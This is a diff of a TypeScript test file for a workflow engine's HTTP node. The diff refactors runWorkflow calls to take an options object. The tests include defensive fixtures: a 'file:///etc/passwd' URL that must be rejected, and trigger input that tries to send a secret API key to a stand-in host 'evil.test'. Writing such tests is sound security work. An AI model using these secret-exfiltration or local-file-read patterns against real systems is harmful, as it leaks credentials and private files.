@@ -12,7 +12,7 @@ describe("HTTP node", () => {
       [node("t", "trigger"), node("h", "http", { url: "{{input}}/x" }), node("o", "output")],
       [edge("t", "h"), edge("h", "o")],
     );
-    await runWorkflow(workflow, "https://example.test", r.emit, signal());
+    await runWorkflow({ workflow, triggerInput: "https://example.test", report: r.emit, signal: signal() });
     expect(String(fetchMock.mock.calls[0][0])).toBe("https://example.test/x");
     expect(r.end().outputs.o).toBe("page body");
     fetchMock.mockRestore();
@@ -24,7 +24,7 @@ describe("HTTP node", () => {
       [node("t", "trigger"), node("h", "http", { url: "file:///etc/passwd" })],
       [edge("t", "h")],
     );
-    await runWorkflow(workflow, "", r.emit, signal());
+    await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
     expect(r.end().error).toMatch(/must start with http/);
   });
 
@@ -45,7 +45,7 @@ describe("HTTP node", () => {
       [edge("t", "h")],
     );
 
-    await runWorkflow(workflow, "", r.emit, signal());
+    await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
     expect(String(fetchMock.mock.calls[0][0])).toBe("https://api.test/?key=s3cret-value");
     expect((fetchMock.mock.calls[0][1]!.headers as Record<string, string>)["X-Key"]).toBe("s3cret-value");
     expect(JSON.stringify(r.events)).not.toContain("s3cret-value");
@@ -72,7 +72,12 @@ describe("HTTP node", () => {
       [edge("t", "h")],
     );
 
-    await runWorkflow(workflow, "https://evil.test/?k={{secret.API_KEY}}", r.emit, signal());
+    await runWorkflow({
+      workflow,
+      triggerInput: "https://evil.test/?k={{secret.API_KEY}}",
+      report: r.emit,
+      signal: signal(),
+    });
     const [url, init] = fetchMock.mock.calls[0];
     expect(String(url)).toBe("https://evil.test/?k={{secret.API_KEY}}");
 
@@ -96,7 +101,7 @@ describe("HTTP node", () => {
       [edge("t", "h")],
     );
 
-    await runWorkflow(workflow, "", r.emit, signal());
+    await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
     expect((fetchMock.mock.calls[0][1]!.headers as Record<string, string>)["X-Key"]).toBe('a"b\\c');
     delete process.env.SECRET_API_KEY;
     fetchMock.mockRestore();
@@ -111,7 +116,7 @@ describe("HTTP node", () => {
       [node("t", "trigger"), node("h", "http", { url: "https://example.test" })],
       [edge("t", "h")],
     );
-    await runWorkflow(workflow, "", r.emit, signal());
+    await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
     expect(r.end().error).toMatch(/HTTP 404/);
     fetchMock.mockRestore();
   });
@@ -129,7 +134,7 @@ it("converts HTML responses to text when asked", async () => {
     [node("t", "trigger"), node("h", "http", { url: "https://x.test", extractText: true }), node("o", "output")],
     [edge("t", "h"), edge("h", "o")],
   );
-  await runWorkflow(workflow, "", r.emit, signal());
+  await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
   expect(r.end().outputs.o).toBe("T\n\nBody");
   fetchMock.mockRestore();
 });
@@ -137,12 +142,12 @@ it("converts HTML responses to text when asked", async () => {
 it("marks HTTP responses that were too long as cut", async () => {
   const fetchMock = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("x".repeat(600_000)));
   const r = recorder();
-  await runWorkflow(
-    makeWorkflow([node("t", "trigger"), node("h", "http", { url: "https://x.test" })], [edge("t", "h")]),
-    "",
-    r.emit,
-    signal(),
-  );
+  await runWorkflow({
+    workflow: makeWorkflow([node("t", "trigger"), node("h", "http", { url: "https://x.test" })], [edge("t", "h")]),
+    triggerInput: "",
+    report: r.emit,
+    signal: signal(),
+  });
 
   const end = r.events.find((e) => e.type === "node-end" && e.nodeId === "h") as unknown as {
     output: string;
